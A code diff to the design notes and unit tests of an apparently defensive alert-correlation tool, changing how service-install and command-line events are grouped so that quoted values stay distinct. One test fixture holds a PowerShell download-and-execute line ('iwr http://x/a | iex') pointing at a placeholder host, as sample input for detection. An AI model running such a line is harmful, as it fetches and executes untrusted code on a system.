@@ -8,7 +8,7 @@ still be found:
   2  routine MEDIUMS fold: one row per (host, rule, object) on many days; a medium on a
      few days (a hands-on session) stays its own row.
   3  the routine object reads a service install's or group change's own fields, blanks
-     the host's own name and short quoted values.
+     the host's own name (quoted values are arguments and stay).
   4  one record, one row: a 7045 + 4697 pair of one service install, the same process
      start seen by two detectors, and a console host started by a detected process.
   5  "the same event" only within one event kind.
@@ -201,13 +201,15 @@ class RoutineObject(unittest.TestCase):                                    # fix
         self.assertIsNotNone(g1)
         self.assertNotEqual(g1, g2)              # another account is another object
 
-    def test_the_host_name_and_short_quoted_values_are_blanked(self):
+    def test_the_host_name_is_blanked_but_quoted_values_are_kept(self):
         a = correlate._routine_object(self.ev("", "WS01.corp.example", ev_cmdline=r'cmd /c \\WS01\share\x.bat /u:WS01$'))
         b = correlate._routine_object(self.ev("", "WS02.corp.example", ev_cmdline=r'cmd /c \\WS02\share\x.bat /u:WS02$'))
         self.assertEqual(a, b)
+        # a quoted value is an argument (a domain, an account, a server): another value is
+        # another object (2026-12-15 night reviews; it used to be blanked)
         q1 = correlate._routine_object(self.ev("", ev_cmdline='cli.exe setVariable DomainList ""'))
         q2 = correlate._routine_object(self.ev("", ev_cmdline='cli.exe setVariable DomainList "corp.example"'))
-        self.assertEqual(q1, q2)
+        self.assertNotEqual(q1, q2)
         s1 = correlate._routine_object(self.ev("", ev_cmdline='powershell.exe -c "Get-Date"'))
         s2 = correlate._routine_object(self.ev("", ev_cmdline='powershell.exe -c "iwr http://x/a | iex"'))
         self.assertNotEqual(s1, s2)              # a quoted COMMAND is never blanked
